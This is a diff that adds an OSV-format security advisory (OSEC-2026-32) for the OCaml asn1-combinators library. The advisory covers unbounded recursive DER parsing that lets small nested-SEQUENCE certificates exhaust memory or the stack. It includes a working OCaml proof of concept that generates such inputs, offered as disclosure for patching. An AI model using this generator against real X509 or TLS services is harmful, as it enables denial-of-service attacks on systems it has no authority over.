@@ -1,0 +1,100 @@
+{
+  "schema_version": "1.7.5",
+  "id": "OSEC-2026-32",
+  "modified": "2026-12-17T13:30:00Z",
+  "published": "2026-12-17T13:30:00Z",
+  "summary": "Deeply nested DER makes X509 decoding uses lots of memory before the schema rejects it",
+  "details": "The generic BER/DER parser in asn1-combinators parses every constructed value\nrecursively, before checking the input against the schema the caller asked\nfor. Each level also copies the remaining nested contents. There is no depth\nlimit.\n\nSo a small certificate made of nested SEQUENCEs costs memory roughly quadratic in its size:\n\n```\n143 KB uses about 2.1 GB of RSS;\n333 KB uses about 11 GB.\n```\n\nThis happens before `x509` or `tls` can reject it as an invalid certificate. A bytecode build also hits `Stack_overflow`, which escapes the `Error` result path.\n\n## Reproduction\n\nThe following source code illustrates the issue:\n\n```OCaml\nlet encode_length length =\n  if length < 0x80 then String.make 1 (Char.chr length)\n  else\n    let rec octets acc value =\n      if value = 0 then acc\n      else octets (Char.chr (value land 0xff) :: acc) (value lsr 8)\n    in\n    let octets = octets [] length in\n    String.of_seq\n      (List.to_seq (Char.chr (0x80 + List.length octets) :: octets))\n\nlet nested depth =\n  let sizes = Array.make (depth + 1) 2 in\n  for index = 1 to depth do\n    sizes.(index) <- 1 + String.length (encode_length sizes.(index -\n1)) + sizes.(index - 1)\n  done;\n  let buffer = Buffer.create sizes.(depth) in\n  for index = depth downto 1 do\n    Buffer.add_string buffer \"\\x30\";\n    Buffer.add_string buffer (encode_length sizes.(index - 1))\n  done;\n  Buffer.add_string buffer \"\\x05\\x00\";\n  Buffer.contents buffer\n\nlet () = match Sys.argv with\n  | [| _ ; x |] ->\n    Memtrace.trace_if_requested ();\n    let data = nested (int_of_string x) in\n    ignore (Asn.decode X509.cert_der data);\n    let pid = Unix.getpid () in\n    (match Tally_rusage.rusage pid with\n     | Ok ru -> Printf.printf \"rss %u\\n\" ru.Tally_rusage.maxrss\n     | _ -> Printf.printf \"rusage failed\\n\")\n  | _ -> assert false\n```\n\n## Timeline\n\n- 2026-11-21 Initial report\n- 2026-12-07 Patch proposed\n- 2026-12-07 Patch verified by reporter\n- 2026-12-08 Release of ocaml-asn1-combinators 0.4.0",
+  "severity": [
+    {
+      "type": "CVSS_V3",
+      "score": "CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:N/I:N/A:H"
+    }
+  ],
+  "affected": [
+    {
+      "package": {
+        "ecosystem": "opam",
+        "name": "asn1-combinators",
+        "purl": "pkg:opam/asn1-combinators"
+      },
+      "ranges": [
+        {
+          "type": "ECOSYSTEM",
+          "events": [
+            {
+              "introduced": "0"
+            },
+            {
+              "fixed": "0.4.0"
+            }
+          ]
+        }
+      ],
+      "versions": [
+        "0.1.0",
+        "0.1.1",
+        "0.1.2",
+        "0.1.3",
+        "0.2.0",
+        "0.2.0-1",
+        "0.2.2",
+        "0.2.3",
+        "0.2.4",
+        "0.2.5",
+        "0.2.6",
+        "0.3.0",
+        "0.3.1",
+        "0.3.2",
+        "0.3.3"
+      ],
+      "ecosystem_specific": {
+        "opam_constraint": "asn1-combinators {< \"0.4.0\"}"
+      }
+    },
+    {
+      "ranges": [
+        {
+          "type": "GIT",
+          "repo": "https://github.com/mirleft/ocaml-asn1-combinators",
+          "events": [
+            {
+              "introduced": "0"
+            },
+            {
+              "fixed": "a5eaf5eda0704bfe8f8478d2e0d333d04f96416a"
+            }
+          ]
+        }
+      ]
+    }
+  ],
+  "references": [
+    {
+      "type": "FIX",
+      "url": "https://github.com/mirleft/ocaml-asn1-combinators/pull/60"
+    }
+  ],
+  "credits": [
+    {
+      "name": "Dickson Wu",
+      "type": "REPORTER"
+    },
+    {
+      "name": "Hannes Mehnert",
+      "type": "COORDINATOR"
+    },
+    {
+      "name": "Hannes Mehnert",
+      "type": "REMEDIATION_DEVELOPER"
+    }
+  ],
+  "database_specific": {
+    "osv": "https://github.com/ocaml/security-advisories/tree/generated-osv/2026/OSEC-2026-32.json",
+    "human_link": "https://github.com/ocaml/security-advisories/tree/main/advisories/2026/OSEC-2026-32.md",
+    "cwe": [
+      "CWE-400",
+      "CWE-674"
+    ]
+  }
+}
